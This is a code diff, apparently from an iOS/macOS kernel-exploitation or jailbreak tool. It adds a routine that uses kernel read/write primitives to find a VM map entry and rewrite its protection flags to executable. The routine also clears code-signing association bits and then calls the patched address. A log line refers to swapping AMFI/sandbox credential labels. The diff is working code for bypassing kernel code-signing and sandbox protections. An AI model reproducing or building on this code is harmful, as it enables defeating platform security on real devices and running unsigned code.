@@ -4604,6 +4604,69 @@ BOOL TCExecProbeRemapTest(uint64_t targetProcAddress, pid_t selfPid,
     BOOL mappedExec = remapOK && remapCode == 0 && targetAddr && found &&
         (postFlags & EPFlagCSMAssociated) && (prot & VM_PROT_EXECUTE) &&
         (!protectCalled || protectRet == 0);
+    /* VM-validation exec probe: remap shares the signed dylib's vnode
+     * vm_object. Patch only protection/maxprot on the marker's entry, keep
+     * csm_associated/rcs/xnu_user_debug clear, then call it. vm_fault will
+     * hash-validate the page against the code signature blob and map it as
+     * XNU_USER_EXEC (no TXM debug-region / allowsInvalidCode required). */
+    if (remapOK && remapCode == 0 && targetAddr && funcOff < mapSize) {
+        uint64_t mAddr = targetAddr + funcOff;
+        uint64_t mEntry = 0;
+        uint32_t mFlags = 0, mScan = 0;
+        BOOL mFound = EPFindEntry(kernel, map, mAddr, &mEntry, &mFlags,
+                                  &mScan);
+        TCTweakCoreWatcherLog([NSString stringWithFormat:
+            @"EPVMEXEC entry found=%d entry=0x%llx scanned=%u flags=0x%08x",
+            mFound, (unsigned long long)mEntry, mScan, mFlags]);
+        if (mFound) {
+            uint64_t oldWord = 0;
+            (void)EPRead(kernel, mEntry + EPEntryFlagsOffset, &oldWord, 8);
+            uint32_t oldF = (uint32_t)oldWord;
+            uint32_t newF = oldF;
+            newF = (newF & ~(uint32_t)(EPFlagProtMask | EPFlagMaxProtMask)) |
+                (5u << EPFlagProtShift) | (7u << EPFlagMaxProtShift);
+            newF &= ~(uint32_t)(EPFlagCSMAssociated |
+                EPFlagResilientCodesign | EPFlagXNUUserDebug);
+            uint64_t newWord = (oldWord & 0xffffffff00000000ULL) |
+                (uint64_t)newF;
+            BOOL wrote = NO;
+            if (newWord != oldWord) {
+                if (newWord > oldWord) {
+                    wrote = [kernel kmax64:mEntry + EPEntryFlagsOffset
+                                      value:newWord];
+                } else {
+                    wrote = [kernel write64:mEntry + EPEntryFlagsOffset
+                                       value:newWord observed:NO];
+                }
+            } else {
+                wrote = YES;
+            }
+            uint64_t backWord = 0;
+            (void)EPRead(kernel, mEntry + EPEntryFlagsOffset, &backWord, 8);
+            TCTweakCoreWatcherLog([NSString stringWithFormat:
+                @"EPVMEXEC patch entry=0x%llx old=0x%x new=0x%x wrote=%d back=0x%x",
+                (unsigned long long)mEntry, oldF, newF, wrote,
+                (uint32_t)backWord]);
+            uint64_t vmRet = 0;
+            NSError *vmErr = nil;
+            EPMsgbuf mbVm = EPMsgbufSnapshot(kernel);
+            BOOL vmCallOK = krw_duo_general_call_address(mAddr, NULL,
+                                                         &vmRet, &vmErr);
+            EPLogMsgbufDelta(kernel, mbVm, @"EPVMEXEC_CALL");
+            TCTweakCoreWatcherLog([NSString stringWithFormat:
+                @"EPVMEXEC call addr=0x%llx callOK=%d ret=0x%llx err=%@",
+                (unsigned long long)mAddr, vmCallOK,
+                (unsigned long long)vmRet,
+                vmErr.localizedDescription ?: @"none"]);
+            if (vmCallOK && (uint32_t)vmRet == 0x5151u) {
+                if (summary) *summary = [NSString stringWithFormat:
+                    @"vmexec marker=0x%llx addr=0x%llx entry=0x%llx flags=0x%08x",
+                    (unsigned long long)vmRet, (unsigned long long)mAddr,
+                    (unsigned long long)mEntry, (uint32_t)backWord];
+                return YES;
+            }
+        }
+    }
     TCTweakCoreWatcherLog(@"EPREMAP starting EPBYPASS (cred label AMFI/sandbox swap + ptrace PT_TRACE_ME)");
     uint64_t markerRet = 0;
     BOOL markerOK = NO;
